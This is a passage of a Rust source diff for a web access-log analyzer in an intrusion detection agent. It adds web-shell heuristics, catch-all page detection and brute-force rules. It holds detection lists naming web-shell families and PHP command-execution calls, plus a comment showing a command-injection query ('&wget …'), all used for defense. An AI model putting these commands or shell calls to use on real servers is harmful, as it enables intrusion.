@@ -17,11 +17,17 @@ use std::sync::{Arc, Mutex, OnceLock};
 use std::time::{Duration, Instant, SystemTime, UNIX_EPOCH};
 
 use regex::Regex;
-use tyrosd_proto::{Detection, LoginEvent};
+use tyrosd_proto::{Detection, LoginEvent, WebStats};
 
+pub mod oss;
+mod oss_norm;
+pub mod clientip;
 pub mod outside;
 pub mod servers;
 pub mod share;
+pub mod stats;
+pub mod json;
+pub mod admin_sources;
 
 fn now_s() -> i64 {
     SystemTime::now().duration_since(UNIX_EPOCH).map(|d| d.as_secs() as i64).unwrap_or(0)
@@ -39,6 +45,13 @@ pub struct DecoyWeb {
 }
 
 static DECOYS: std::sync::RwLock<Vec<DecoyWeb>> = std::sync::RwLock::new(Vec::new());
+
+/// 0.9.21: the xmlrpc multicall rule (default off, see `Analyzer::xmlrpc_multi`); agent.toml `web_xmlrpc_multicall`
+static XMLRPC_MULTI: AtomicBool = AtomicBool::new(false);
+
+pub fn set_xmlrpc_multicall(on: bool) {
+    XMLRPC_MULTI.store(on || std::env::var("TYROSD_XMLRPC_MULTICALL").is_ok_and(|v| v == "1"), Ordering::Relaxed);
+}
 
 pub fn set_decoys(v: Vec<DecoyWeb>) {
     *DECOYS.write().unwrap_or_else(|e| e.into_inner()) = v;
@@ -72,12 +85,14 @@ pub struct Req {
     pub status: u16,
     pub size: u64,
     pub ua: String,
+    /// time of the request from the log line (epoch ms; 0 = not readable)
+    pub ts_ms: i64,
 }
 
 fn re_line() -> &'static Regex {
     static R: OnceLock<Regex> = OnceLock::new();
     R.get_or_init(|| {
-        Regex::new(r#"^(?:(\S+):\d+ )?(\S+) \S+ \S+ \[[^\]]+\] "([A-Z]{3,10}) (\S+)(?: [^"]*)?" (\d{3}) (\d+|-)(?: "[^"]*" "([^"]*)")?"#).unwrap()
+        Regex::new(r#"^(?:(\S+):\d+ )?(\S+) \S+ \S+ \[[^\]]+\] "([A-Z]{3,10}) (\S+)(?: [^"]*)?" (\d{3}) (\d+|-)(?: "([^"]*)" "([^"]*)")?"#).unwrap()
     })
 }
 
@@ -116,11 +131,50 @@ fn decode(s: &str, plus: bool) -> String {
     String::from_utf8_lossy(&out).into_owned()
 }
 
+/// Time of a log line in epoch milliseconds: `[10/Oct/2000:13:55:36 -0700]` (nginx `$time_local`, Apache `%t`). 0 = not readable.
+/// No time library: days since 1970 from the civil date. The line has a one-second raster.
+pub fn log_time_ms(line: &str) -> i64 {
+    let Some(a) = line.find(" [") else { return 0 };
+    let Some(b) = line[a + 2..].find(']') else { return 0 };
+    let t = &line[a + 2..a + 2 + b];
+    // 10/Oct/2000:13:55:36 -0700
+    let (stamp, zone) = t.split_once(' ').unwrap_or((t, "+0000"));
+    let mut it = stamp.split(['/', ':']);
+    let (Some(d), Some(mon), Some(y), Some(h), Some(mi), Some(s)) = (it.next(), it.next(), it.next(), it.next(), it.next(), it.next()) else { return 0 };
+    let (Ok(d), Ok(y), Ok(h), Ok(mi), Ok(s)) = (d.parse::<i64>(), y.parse::<i64>(), h.parse::<i64>(), mi.parse::<i64>(), s.parse::<i64>()) else { return 0 };
+    let Some(m) = ["Jan", "Feb", "Mar", "Apr", "May", "Jun", "Jul", "Aug", "Sep", "Oct", "Nov", "Dec"].iter().position(|x| x.eq_ignore_ascii_case(mon)) else { return 0 };
+    if !(1970..=2200).contains(&y) || !(1..=31).contains(&d) || h > 23 || mi > 59 || s > 60 {
+        return 0;
+    }
+    let zb = zone.as_bytes();
+    let off = if zb.len() == 5 && (zb[0] == b'+' || zb[0] == b'-') && zb[1..].iter().all(|c| c.is_ascii_digit()) {
+        let hh = (zb[1] - b'0') as i64 * 10 + (zb[2] - b'0') as i64;
+        let mm = (zb[3] - b'0') as i64 * 10 + (zb[4] - b'0') as i64;
+        (hh * 3600 + mm * 60) * if zb[0] == b'-' { -1 } else { 1 }
+    } else {
+        0
+    };
+    // days from civil (Howard Hinnant)
+    let (mo, yy) = (m as i64 + 1, if m < 2 { y - 1 } else { y });
+    let era = yy.div_euclid(400);
+    let yoe = yy - era * 400;
+    let doy = (153 * (if mo > 2 { mo - 3 } else { mo + 9 }) + 2) / 5 + d - 1;
+    let doe = yoe * 365 + yoe / 4 - yoe / 100 + doy;
+    let days = era * 146_097 + doe - 719_468;
+    (days * 86_400 + h * 3600 + mi * 60 + s - off) * 1000
+}
+
 pub fn parse_line(line: &str) -> Option<Req> {
+    parse_line_x(line).map(|(r, _)| r)
+}
+
+/// `parse_line` plus the referer text of the line (None = the format has none). The text is only for the 0.9.21 statistics, which
+/// classify it and drop it.
+pub fn parse_line_x(line: &str) -> Option<(Req, Option<&str>)> {
     let c = re_line().captures(line)?;
     let target = &c[4];
     let (path, query) = target.split_once('?').unwrap_or((target, ""));
-    Some(Req {
+    let req = Req {
         vhost: c.get(1).map(|m| m.as_str().to_string()).unwrap_or_default(),
         ip: c[2].to_string(),
         method: c[3].to_string(),
@@ -128,8 +182,27 @@ pub fn parse_line(line: &str) -> Option<Req> {
         query: query.chars().take(200).collect(),
         status: c[5].parse().ok()?,
         size: c[6].parse().unwrap_or(0),
-        ua: c.get(7).map(|m| m.as_str().chars().take(160).collect()).unwrap_or_default(),
-    })
+        ua: c.get(8).map(|m| m.as_str().chars().take(160).collect()).unwrap_or_default(),
+        ts_ms: log_time_ms(line),
+    };
+    Some((req, c.get(7).map(|m| m.as_str())))
+}
+
+/// Does one of the older rules flag this request (besides `attack_pattern`)? Sensitive file, scanner path (also counted in the
+/// probing statistics), login attempt (brute force), or a detection the analyzer just produced for it. The trial patterns stay
+/// silent then (no double counting, review 2026-12-19 M4).
+pub fn legacy_flagged(r: &Req, outs: &[Out]) -> Option<&'static str> {
+    if outs.iter().any(|o| matches!(o, Out::Detect(_))) {
+        Some("detection")
+    } else if sensitive(&r.path).is_some() {
+        Some("sensitive")
+    } else if scanner_path(&r.path) {
+        Some("scanner_path")
+    } else if login_attempt(r).is_some() {
+        Some("login")
+    } else {
+        None
+    }
 }
 
 /// Archive or database dump – a typical way to carry data off through the website (L6, 0.9.4)
@@ -147,6 +220,27 @@ const PLACEHOLDER_MAX_BYTES: u64 = 1024;
 
 /// at least this many bytes served count as a real download of an archive
 pub const ARCHIVE_MIN_BYTES: u64 = 1024 * 1024;
+
+/// Catch-all detection (0.9.20): answers of 200 with (almost) the same size for at least this many different probe addresses
+/// (the website's home page counts for two) are the application's one fallback page, not the sensitive file.
+const CATCHALL_VOTES: usize = 3;
+/// Window in which the evidence of a cluster is valid, and the largest page that can be a catch-all page
+const CATCHALL_WINDOW: Duration = Duration::from_secs(3600);
+const CATCHALL_MAX_BYTES: u64 = 128 * 1024;
+
+/// Equally sized answers (+-64 bytes) of one website: distinct probe addresses (hashes, at most 8) and whether the home page
+/// answered with that size
+struct CatchCluster {
+    size: u64,
+    paths: Vec<u64>,
+    home: bool,
+    last: Instant,
+}
+
+/// Address that scanners probe (sensitive file, admin/debug tool, installer)
+fn probe_like(p: &str) -> bool {
+    sensitive(p).is_some() || scanner_path(p) || exposed_tool(p).is_some() || installer_path(p)
+}
 
 fn is_php(p: &str) -> bool {
     let l = p.to_ascii_lowercase();
@@ -209,11 +303,146 @@ fn in_upload_dir(p: &str) -> bool {
     ["/uploads/", "/upload/", "/images/", "/media/", "/files/", "/tmp/", "/cache/", "/assets/"].iter().any(|d| l.contains(d))
 }
 
+/// How young the file behind a POST to a PHP address in an upload folder must be (modification time) to keep "high" although
+/// the agent did not see it being created (older web shell, git deploy, file events missed). Review M1 (0.9.20).
+const UPLOAD_PHP_YOUNG_DAYS: u64 = 14;
+
+/// Names that scream "web shell" (stem of the file name, split at non-alphanumerics, lower case). Words that legitimate scripts use too
+/// (`upload`, `uploader`, `cmd`, `eval`, `adminer`, `filemanager`, `mini`, `hack`) are NOT here: they count only together with
+/// suspicious content (see `php_content_hint`).
+const SHELL_WORDS: &[&str] = &["shell", "c99", "r57", "wso", "b374k", "webshell", "backdoor", "alfa", "indoxploit", "bypass", "exploit"];
+
+/// A PHP file in an upload/cache/tmp folder with a name or ending that no plugin uses: odd ending (`.phtml`, `.phar`, `.pht`, `.php5`,
+/// `.php7`), double ending (`image.jpg.php`), hidden file, very short name (`a.php`, `1.php`) or a known shell word. A long hex name
+/// or a word like `upload` is only a weak hint (`weak_php_name`) and decides nothing alone.
+pub fn unusual_php_name(url_path: &str) -> Option<&'static str> {
+    let l = url_path.to_ascii_lowercase();
+    let name = l.rsplit('/').next().unwrap_or("");
+    if [".phtml", ".phar", ".php5", ".php7", ".pht"].iter().any(|e| name.ends_with(e)) {
+        return Some("odd_ending");
+    }
+    let stem = name.strip_suffix(".php").unwrap_or(name);
+    if name.starts_with('.') {
+        return Some("hidden");
+    }
+    if [".jpg", ".jpeg", ".png", ".gif", ".ico", ".txt", ".pdf", ".zip", ".css", ".js"].iter().any(|e| stem.ends_with(e)) {
+        return Some("double_ending");
+    }
+    if stem.len() <= 2 {
+        return Some("short_name");
+    }
+    let words: Vec<&str> = stem.split(|c: char| !c.is_ascii_alphanumeric()).collect();
+    if words.iter().any(|w| SHELL_WORDS.contains(w)) {
+        return Some("shell_word");
+    }
+    None
+}
+
+/// Names that fit a web shell as well as a legitimate script (hex string, `upload`, `cmd` ...): only a hint
+pub fn weak_php_name(url_path: &str) -> bool {
+    let l = url_path.to_ascii_lowercase();
+    let stem = l.rsplit('/').next().unwrap_or("").trim_end_matches(".php").to_string();
+    (stem.len() >= 8 && stem.chars().all(|c| c.is_ascii_hexdigit()))
+        || stem.split(|c: char| !c.is_ascii_alphanumeric()).any(|w| ["cmd", "eval", "upload", "uploader", "adminer", "filemanager", "mini", "hack"].contains(&w))
+}
+
+/// PHP calls that web shells are made of; looked for in the first `CONTENT_PEEK` bytes of the file (case-insensitive, followed by `(`,
+/// not part of a longer name or a method call). Plugin scripts hardly ever contain them in their head.
+const SHELL_CALLS: &[&str] = &["eval", "assert", "base64_decode", "gzinflate", "gzuncompress", "str_rot13", "system", "passthru", "shell_exec", "proc_open", "popen", "exec", "create_function"];
+const CONTENT_PEEK: usize = 4096;
+
+/// Looks at the head of a regular file (read only, at most `CONTENT_PEEK` bytes, never blocks on a special file) and names the first call of
+/// `SHELL_CALLS` it finds. Limit: a shell whose first 4 KiB are clean (long header comment, payload behind it) is not found.
+pub fn php_content_hint(path: &std::path::Path) -> Option<&'static str> {
+    use std::io::Read;
+    use std::os::unix::fs::OpenOptionsExt;
+    let f = std::fs::OpenOptions::new().read(true).custom_flags(libc::O_NONBLOCK).open(path).ok()?;
+    if !f.metadata().ok()?.is_file() {
+        return None;
+    }
+    let mut buf = Vec::with_capacity(CONTENT_PEEK);
+    f.take(CONTENT_PEEK as u64).read_to_end(&mut buf).ok()?;
+    buf.make_ascii_lowercase();
+    for call in SHELL_CALLS {
+        let c = call.as_bytes();
+        let mut from = 0;
+        while let Some(pos) = buf[from..].windows(c.len()).position(|w| w == c) {
+            let at = from + pos;
+            from = at + 1;
+            let before = if at == 0 { b' ' } else { buf[at - 1] };
+            if before.is_ascii_alphanumeric() || before == b'_' || before == b'>' || before == b':' || before == b'$' {
+                continue;
+            }
+            let mut k = at + c.len();
+            while k < buf.len() && (buf[k] == b' ' || buf[k] == b'\t') {
+                k += 1;
+            }
+            if k < buf.len() && buf[k] == b'(' {
+                return Some(call);
+            }
+        }
+    }
+    None
+}
+
+/// Judgement of a POST to a PHP file in an upload folder that the agent has not seen being created: `(keep_high, why)`.
+/// High stays for a strong unusual name, for a young file (modification time within `UPLOAD_PHP_YOUNG_DAYS`), for a head with shell
+/// calls and wherever the file cannot be looked at (unknown webroot, file not found under any root). Only an old file with an
+/// ordinary name and a clean head is "medium". The modification time is the attacker's to set (`touch -d`): it only ever ADDS a reason
+/// for "high", the content check does not depend on it.
+fn upload_php_judgement(roots: &[String], url_path: &str) -> (bool, String) {
+    if let Some(w) = unusual_php_name(url_path) {
+        return (true, w.to_string());
+    }
+    if roots.is_empty() {
+        return (true, "webroot_unknown".into());
+    }
+    let rel = url_path.trim_start_matches('/');
+    if rel.split('/').any(|c| c == ".." || c == ".") {
+        return (true, "path_unclear".into());
+    }
+    for r in roots.iter().take(50) {
+        let p = std::path::Path::new(r).join(rel);
+        if let Ok(m) = std::fs::metadata(&p) {
+            if m.is_file() {
+                if let Some(call) = php_content_hint(&p) {
+                    return (true, format!("content_{call}"));
+                }
+                let age = m.modified().ok().and_then(|t| t.elapsed().ok()).map(|d| d.as_secs());
+                return match age {
+                    Some(a) if a >= UPLOAD_PHP_YOUNG_DAYS * 86400 => (false, format!("old_file_{}d{}", a / 86400, if weak_php_name(url_path) { "_weak_name_clean_head" } else { "_clean_head" })),
+                    Some(a) => (true, format!("young_file_{}d", a / 86400)),
+                    None => (true, "mtime_unknown".into()),
+                };
+            }
+        }
+    }
+    (true, "file_not_found".into())
+}
+
 /// Newly created PHP files from file monitoring (path → (time, creating process)), 7 days.
 #[derive(Default)]
 pub struct RecentPhp {
     files: Mutex<HashMap<String, (i64, String)>>,
+    /// new PHP files outside upload/cache/tmp folders per 10 minutes (bucket = time / 600): many at once = update or deploy
+    waves: Mutex<HashMap<i64, u32>>,
 }
+
+/// Names that every update, plugin and deploy recreates: a request for them is a visitor, not a web shell.
+/// (0.9.20, review N1: a GET on `/wp-login.php` after a core update was rated "new PHP file requested".)
+fn standard_php(url_path: &str) -> bool {
+    let l = url_path.to_ascii_lowercase();
+    let name = l.rsplit('/').next().unwrap_or("");
+    ["index.php", "wp-login.php", "wp-cron.php", "xmlrpc.php", "wp-load.php", "wp-blog-header.php", "wp-settings.php", "wp-signup.php", "wp-activate.php", "wp-comments-post.php", "wp-links-opml.php", "wp-mail.php", "wp-trackback.php", "app.php", "app_dev.php", "front.php", "cron.php", "admin.php", "install.php", "upgrade.php", "update.php", "console.php", "server.php", "artisan", "autoload.php"].contains(&name)
+        || l.starts_with("/wp-admin/")
+        || l.starts_with("/wp-includes/")
+        || l.starts_with("/administrator/")
+        || l.starts_with("/core/")
+        || l.starts_with("/vendor/")
+}
+
+/// New files of one 10-minute window (and the neighbours) from which on it counts as an update/deploy, not a single drop.
+const MASS_MIN: u32 = 20;
 
 impl RecentPhp {
     pub const KEEP_S: i64 = 7 * 86400;
@@ -231,20 +460,53 @@ impl RecentPhp {
                 return; // e.g. large deploys without a marker – limit memory
             }
         }
-        f.insert(path.to_string(), (now_s(), comm.to_string()));
+        let now = now_s();
+        if f.insert(path.to_string(), (now, comm.to_string())).is_none() && !in_upload_dir(path) {
+            let mut w = self.waves.lock().unwrap_or_else(|e| e.into_inner());
+            *w.entry(now / 600).or_insert(0) += 1;
+            if w.len() > 1100 {
+                let old = (now - Self::KEEP_S) / 600;
+                w.retain(|b, _| *b >= old);
+            }
+        }
     }
 
-    /// Does the URL path (end of the file path) match a newly created file?
-    pub fn find(&self, url_path: &str) -> Option<(String, i64, String)> {
-        if !(is_php(url_path) || is_archive(url_path)) || url_path.len() < 5 {
+    /// Were many PHP files created around this time (outside upload folders)? Then it is an update or deploy.
+    fn mass_change(&self, t: i64) -> bool {
+        let w = self.waves.lock().unwrap_or_else(|e| e.into_inner());
+        let b = t / 600;
+        (b - 1..=b + 1).map(|k| w.get(&k).copied().unwrap_or(0)).sum::<u32>() >= MASS_MIN
+    }
+
+    /// Does the URL path match a newly created file? 0.9.20 (review N1): only the exact path counts - webroot + URL path
+    /// (with unknown webroots only the end of the file path, but then never for standard names). Standard names
+    /// (`index.php`, `wp-login.php`, `wp-admin/*.php` …) created together with many other files (update, deploy) are no new file;
+    /// upload, cache and tmp folders stay sharp in every case.
+    pub fn find(&self, url_path: &str, roots: &[String]) -> Option<(String, i64, String)> {
+        if !(is_php(url_path) || is_archive(url_path)) || url_path.len() < 5 || !url_path.starts_with('/') || url_path.contains("..") {
             return None;
         }
         let cut = now_s() - Self::KEEP_S;
-        let f = self.files.lock().unwrap_or_else(|e| e.into_inner());
-        f.iter()
-            .filter(|(p, (t, _))| *t > cut && p.ends_with(url_path))
-            .max_by_key(|(_, (t, _))| *t)
-            .map(|(p, (t, c))| (p.clone(), *t, c.clone()))
+        let std_name = standard_php(url_path);
+        let hit = {
+            let f = self.files.lock().unwrap_or_else(|e| e.into_inner());
+            f.iter()
+                .filter(|(p, (t, _))| {
+                    *t > cut
+                        && if roots.is_empty() {
+                            p.ends_with(url_path) && !(std_name && !in_upload_dir(p))
+                        } else {
+                            roots.iter().any(|r| p.len() == r.trim_end_matches('/').len() + url_path.len() && p.starts_with(r.trim_end_matches('/')) && p.ends_with(url_path))
+                        }
+                })
+                .max_by_key(|(_, (t, _))| *t)
+                .map(|(p, (t, c))| (p.clone(), *t, c.clone()))
+        };
+        let (p, t, c) = hit?;
+        if std_name && !in_upload_dir(&p) && self.mass_change(t) {
+            return None;
+        }
+        Some((p, t, c))
     }
 
     pub fn save(&self, path: &str) {
@@ -260,7 +522,9 @@ impl RecentPhp {
         let mut f = self.files.lock().unwrap_or_else(|e| e.into_inner());
         for e in v {
             if let (Some(p), Some(t), Some(c)) = (e[0].as_str(), e[1].as_i64(), e[2].as_str()) {
-                f.insert(p.to_string(), (t, c.to_string()));
+                if f.insert(p.to_string(), (t, c.to_string())).is_none() && !in_upload_dir(p) {
+                    *self.waves.lock().unwrap_or_else(|e| e.into_inner()).entry(t / 600).or_insert(0) += 1;
+                }
             }
         }
     }
@@ -271,6 +535,8 @@ impl RecentPhp {
 pub enum Out {
     Detect(Detection),
     Login(LoginEvent),
+    /// 0.9.21: web traffic of one closed 5-minute bucket (`stats`)
+    Stats(WebStats),
 }
 
 /// Evaluation across all logs (failed attempts per IP, deduplication, limiting).
@@ -294,6 +560,8 @@ pub struct Analyzer {
     pub handlers: (bool, bool),
     /// per website: sizes of the fallback page served with 200 for non-existent addresses
     fallback: HashMap<String, Vec<u64>>,
+    /// 0.9.20: catch-all detection from the log alone (per website or log file)
+    catchall: HashMap<String, Vec<CatchCluster>>,
     /// Sizes of 302 responses to requests other than the login, per website/log ("redirects everything", e.g. plugins
     /// that hide wp-login.php – real case: a website answers everything with 302 → /)
     redirects: HashMap<String, Vec<u64>>,
@@ -306,6 +574,14 @@ pub struct Analyzer {
     /// Login brute force (0.9.17): per IP the weighted attempts on login addresses in the current window, and whether the
     /// IP was already reported in it. At most `BF_MAX_IPS` entries – a flood from outside never grows memory.
     bf: HashMap<String, (Instant, u32, bool)>,
+    /// addresses with a successful WordPress login or xmlrpc answers other than the fault size (review N6): their small answers never count as failed logins
+    legit: HashMap<String, Instant>,
+    /// 0.9.21: addresses with a CONFIRMED WordPress login (not those that only got other xmlrpc answers): never counted by the multicall rule
+    legit_login: HashMap<String, Instant>,
+    /// 0.9.21 (xmlrpc multicall rule, off by default): per address (window start, answers of mid size, a 401/403 was seen)
+    xml_multi: HashMap<String, (Instant, u32, bool)>,
+    /// 0.9.21: known admin sources per website (opened at the first admin request; `None` = not yet or switched off)
+    admin: Option<admin_sources::AdminSources>,
 }
 
 /// Probing requests of one IP after which the statistics go out early (default threshold of the measure "web scanner")
@@ -408,6 +684,10 @@ const BF_MAX_IPS: usize = 2000;
 /// A `system.multicall` with many passwords is one request: its answer (one fault entry per password) is far bigger than
 /// the answer to a normal call – such an answer counts as a whole series
 const BF_XMLRPC_BIG: u64 = 8000;
+/// Review N6: the answer to ONE wrong login via `wp.getUsersBlogs` is HTTP 200 with a small fault XML (about 380-450 bytes, other
+/// languages and WordPress versions a bit more or less). Answers of this size count as a failed attempt - but never for an address that
+/// got a different xmlrpc answer (an app or Jetpack: successful calls have other sizes) or a confirmed WordPress login before.
+const BF_XMLRPC_FAULT: std::ops::RangeInclusive<u64> = 300..=600;
 
 /// Login address of a well-known application (path table, only method, path, status and size from the access log – no
 /// request bodies, no passwords). `Some(weight)` for a request that looks like a login attempt: a POST to the login form or
@@ -443,6 +723,55 @@ pub fn login_attempt(r: &Req) -> Option<u32> {
     PATHS.iter().any(|p| l.ends_with(p)).then_some(1)
 }
 
+/// How much of a file the answer to a plain request contained
+#[derive(Debug, PartialEq, Eq, Clone, Copy)]
+pub enum AnswerShare {
+    /// (nearly) all, or too small to judge
+    Whole,
+    /// 1 % to under 50 % of a file over 64 KB (compression, aborted transfer)
+    Part,
+    /// under 1 % of a file over 64 KB and under 32 KB served: a stand-in page (catch-all, error page with status 200)
+    StandIn,
+}
+
+/// 0.9.19: answer size against the size of the file found on disk. Only a plain full request (200, GET) is judged; a range answer
+/// (206), HEAD and small files are `Whole`.
+pub fn answer_share(r: &Req, file_size: u64) -> AnswerShare {
+    if r.status != 200 || r.method != "GET" || file_size <= 64 * 1024 {
+        return AnswerShare::Whole;
+    }
+    // a stand-in page is small; a transfer that was cut after hundreds of KB is data that has left (Part, still reported)
+    if r.size.saturating_mul(100) < file_size && r.size < 32 * 1024 {
+        AnswerShare::StandIn
+    } else if r.size.saturating_mul(2) < file_size {
+        AnswerShare::Part
+    } else {
+        AnswerShare::Whole
+    }
+}
+
+/// 0.9.19 (real case 16.12.: a travel page `/en/trips/coast/sights/horizon/` was taken for the Laravel
+/// dashboard): Telescope and Horizon sit at the start of the path (`/horizon`, `/telescope/requests`), or - when the app
+/// mounts them under a prefix (`/admin/horizon`, `/ops/telescope/queries`) - the name is followed by nothing or by a known
+/// dashboard path and the prefix is short (at most 2 folders, not a language folder). Deep content paths are pages.
+/// `l` is lower case, query already removed.
+fn dashboard_path(l: &str, name: &str) -> bool {
+    const SUB: &[&str] = &["dashboard", "api", "telescope-api", "requests", "queries", "exceptions", "logs", "dumps", "jobs", "batches", "commands",
+        "events", "mail", "models", "notifications", "redis", "schedule", "views", "cache", "gates", "client-requests", "monitoring", "metrics",
+        "failed", "silenced", "masters", "workload", "recent", "pending", "completed", "tags", "css", "js", "app.js", "app.css"];
+    let segs: Vec<&str> = l.split('?').next().unwrap_or(l).split('/').filter(|s| !s.is_empty()).collect();
+    let Some(i) = segs.iter().position(|s| *s == name) else { return false };
+    if i == 0 {
+        return true;
+    }
+    let lang = |s: &str| {
+        let b = s.as_bytes();
+        (b.len() == 2 && b.iter().all(u8::is_ascii_lowercase)) || (b.len() == 5 && b[2] == b'-' && b[..2].iter().all(u8::is_ascii_lowercase))
+    };
+    let rest = segs.get(i + 1);
+    i <= 2 && !lang(segs[0]) && rest.is_none_or(|r| SUB.contains(r)) && !segs[i + 1..].iter().any(|s| s.contains('.') && !SUB.contains(s))
+}
+
 /// Debug and administration tools of frameworks that must never answer a stranger (lab 10.12.2026, `debug-seite`): Laravel
 /// Ignition (remote code execution, CVE-2021-3129), debugbar, Symfony profiler and `app_dev.php`, Telescope and Horizon, the
 /// TYPO3 Install Tool. A 2xx answer to a request means the page is reachable. Returns (what, severity). Only the path.
@@ -455,7 +784,7 @@ pub fn exposed_tool(path: &str) -> Option<(&'static str, &'static str)> {
         Some(("Framework debug toolbar/profiler (configuration, queries, secrets)", "high"))
     } else if l.ends_with("/app_dev.php") || l.contains("/app_dev.php/") || l.ends_with("/config.php") && l.contains("/web/config.php") {
         Some(("Symfony development front controller (debug mode)", "high"))
-    } else if seg("telescope") || seg("horizon") {
+    } else if dashboard_path(&l, "telescope") || dashboard_path(&l, "horizon") {
         Some(("Laravel Telescope/Horizon dashboard", "medium"))
     } else if l.ends_with("/typo3/install.php") || l.contains("/typo3/sysext/install/") && !l.contains("/resources/") {
         Some(("TYPO3 Install Tool", "high"))
@@ -498,7 +827,7 @@ pub fn attack_pattern(r: &Req) -> Option<&'static str> {
         if whole || re.is_match(&path) || plain.iter().any(|p| re.is_match(p)) || form.iter().any(|p| form_re.is_match(p)) {
             return Some(k);
         }
-        // CGI programs that read QUERY_STRING unsplit (routers, `?1.1.1.1&wget …`): a raw `&` before a command still
+        // CGI programs that read QUERY_STRING unsplit (routers, `?198.51.100.1&wget …`): a raw `&` before a command still
         // counts unless the word is a parameter name (`&id=5`, `&cat[]=3`)
         if *k == "command" && !q.is_empty() && amp_command().is_match(&q) {
             return Some(k);
@@ -747,7 +1076,7 @@ impl Analyzer {
     pub const MAX_PER_MIN: u32 = 60;
 
     pub fn new(recent: Arc<RecentPhp>) -> Self {
-        Analyzer { recent, probes: HashMap::new(), probes_since: Instant::now(), probes_urgent: false, probes_sure: false, handlers: apache_handlers(), fallback: HashMap::new(), redirects: HashMap::new(), fails: HashMap::new(), pending_wp: HashMap::new(), bf: HashMap::new(), roots: Vec::new(), sites: HashMap::new(), logins: tyrosd_source_auth::Aggregator::new(Duration::from_secs(300)), seen: HashMap::new(), budget: (Instant::now(), 0) }
+        Analyzer { recent, probes: HashMap::new(), probes_since: Instant::now(), probes_urgent: false, probes_sure: false, handlers: apache_handlers(), fallback: HashMap::new(), catchall: HashMap::new(), redirects: HashMap::new(), fails: HashMap::new(), pending_wp: HashMap::new(), bf: HashMap::new(), legit: HashMap::new(), legit_login: HashMap::new(), xml_multi: HashMap::new(), admin: None, roots: Vec::new(), sites: HashMap::new(), logins: tyrosd_source_auth::Aggregator::new(Duration::from_secs(300)), seen: HashMap::new(), budget: (Instant::now(), 0) }
     }
 
     fn once(&mut self, key: &str) -> bool {
@@ -796,6 +1125,12 @@ impl Analyzer {
     /// `feed` with the result of `attack_pattern` already known (0.9.13: checked once per line, also used for the
     /// proxy share)
     pub fn feed_checked(&mut self, r: &Req, log: &str, attack: Option<&'static str>) -> Vec<Out> {
+        // 0.9.20: trial chain correlation (only while the eBPF sensors run): the request is noted for the join with the
+        // program it may start; nothing else happens with it here
+        if tyrosd_core::chain::enabled() {
+            let now_ms = std::time::SystemTime::now().duration_since(std::time::UNIX_EPOCH).map(|d| d.as_millis() as i64).unwrap_or(0);
+            tyrosd_core::chain::note_web(now_ms, r.ts_ms, &r.ip, &r.method, &r.path, r.status, r.size);
+        }
         let mut out = Vec::new();
         let ok = (200..300).contains(&r.status);
         let site = if r.vhost.is_empty() { String::new() } else { format!(" on {}", r.vhost) };
@@ -821,7 +1156,7 @@ Decoy #{}", d.id), format!("decoy:{}", d.id))
 
         // 1a. a newly created archive or dump is downloaded (L6): data leaving through the website
         if r.status == 200 && r.size >= ARCHIVE_MIN_BYTES && is_archive(&r.path) {
-            if let Some((file, t, comm)) = self.recent.find(&r.path) {
+            if let Some((file, t, comm)) = self.recent.find(&r.path, &self.roots) {
                 if self.once(&format!("archive|{file}|{}", r.ip)) {
                     let age_h = (now_s() - t) / 3600;
                     out.push(Self::detection(
@@ -837,7 +1172,7 @@ Decoy #{}", d.id), format!("decoy:{}", d.id))
         }
         // 1. a newly created PHP file is requested
         if ok && is_php(&r.path) {
-            if let Some((file, t, comm)) = self.recent.find(&r.path) {
+            if let Some((file, t, comm)) = self.recent.find(&r.path, &self.roots) {
                 if self.once(&format!("new_php|{file}|{}", r.ip)) {
                     let by_web = web_process(&comm);
                     let age_h = (now_s() - t) / 3600;
@@ -853,8 +1188,25 @@ Decoy #{}", d.id), format!("decoy:{}", d.id))
         }
         // 2. POST to PHP in upload/media directories
         if r.method == "POST" && ok && is_php(&r.path) && in_upload_dir(&r.path) && self.once(&format!("post_upload|{}|{}", r.path, r.ip)) {
-            out.push(Self::detection("web_post_php_upload_dir", "high", "POST to a PHP file in the upload folder", who.clone(), format!("{}|{}", r.path, r.ip)));
+            // 0.9.20 (review M6): path alone is no proof (plugin/connector scripts live in uploads too). Only a file the agent saw being
+            // created (`recent`) stays "high"; the central server blocks on high/critical only and shows `file_new` as evidence.
+            // Review M1: "medium" only for an existing, old file with an ordinary name (see `upload_php_judgement`); everything the agent cannot
+            // look at, every unusual name and every young file stays "high" as before.
+            let new = self.recent.find(&r.path, &self.roots).is_some();
+            let (high, why) = if new { (true, "seen_created".to_string()) } else { upload_php_judgement(&self.roots, &r.path) };
+            out.push(Self::detection(
+                "web_post_php_upload_dir",
+                if high { "high" } else { "medium" },
+                "POST to a PHP file in the upload folder",
+                format!("{who}
+file_new: {new}
+file_check: {why}"),
+                format!("{}|{}", r.path, r.ip),
+            ));
         }
+        // 2b. catch-all of the application (0.9.20): the same size for many different probe addresses
+        let site_key = if r.vhost.is_empty() { log.to_string() } else { r.vhost.clone() };
+        let catch_all = !own_check && self.catchall_observe(r, &site_key);
         // 3. sensitive file served – only if it really exists on disk. Many applications
         //    (WordPress, Laravel, shops) serve the home page with 200 for every unknown address;
         //    that is not a data leak.
@@ -866,9 +1218,9 @@ Decoy #{}", d.id), format!("decoy:{}", d.id))
                     "/server-status" => self.handlers.0,
                     "/server-info" => self.handlers.1,
                     _ => false,
-                } && !self.is_fallback(r);
+                } && !self.is_fallback(r) && !catch_all;
                 let file = if handler || self.roots.is_empty() { None } else { locate(&self.roots, &r.path) };
-                // 0.9.18 (A1): a catch-all answers every address with the same tiny placeholder and 200 – a response of
+                // 0.9.18 (A1): a catch-all answers every address with the same tiny placeholder and 200 - a response of
                 // less than 1 % of a file of 4 KiB or more AND less than 1 KiB in absolute terms is not that file (a
                 // partial transfer is status 206 and never reaches this rule); compressed dumps stay far above this ratio.
                 // Review B2: larger partial answers (aborted downloads: web servers log status 200 with the bytes sent)
@@ -877,6 +1229,13 @@ Decoy #{}", d.id), format!("decoy:{}", d.id))
                 let small = file.as_ref().is_some_and(|(_, sz)| *sz >= TRUNCATED_MIN_FILE && r.size.saturating_mul(100) < *sz);
                 let truncated = !handler && !own_check && small && r.size < PLACEHOLDER_MAX_BYTES && placeholder_candidate(&r.path);
                 let partial = !handler && !own_check && small && !truncated;
+                // 0.9.19, merged with the above (never weaker than either): a stand-in page is dropped without a note ONLY when this
+                // website has answered other addresses with a page of the same size before (its fallback page), the answer is under
+                // 4 KB and under 1 % of a file over 64 KB. Anything else keeps the 0.9.18 rating (a real hit, "high"), so the first
+                // bytes of a dump are never explained away by a size an attacker could have taught the site, and a compressed or
+                // cut download is never lowered.
